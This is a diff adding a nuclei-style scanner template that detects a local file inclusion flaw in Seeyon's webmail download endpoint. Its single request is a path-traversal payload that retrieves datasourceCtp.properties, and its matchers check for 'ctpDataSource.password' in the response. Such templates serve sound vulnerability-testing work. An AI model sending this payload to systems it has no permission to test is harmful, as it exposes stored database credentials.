@@ -1,0 +1,36 @@
+id: CNVD-2020-62422
+name: Seeyon - Local File Inclusion
+author: pikpikcu
+severity: medium
+description: Seeyon is vulnerable to local file inclusion.
+tags:
+- cnvd
+- cnvd2020
+- lfi
+- seeyon
+- vuln
+- nuclei
+references:
+- https://blog.csdn.net/m0_46257936/article/details/113150699
+info:
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /seeyon/webmail.do?method=doDownloadAtt&filename=index.jsp&filePath=../conf/datasourceCtp.properties
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    condition: and
+    part: header
+    words:
+    - application/x-msdownload
+    case-insensitive: true
+  - type: word
+    condition: and
+    words:
+    - ctpDataSource.password
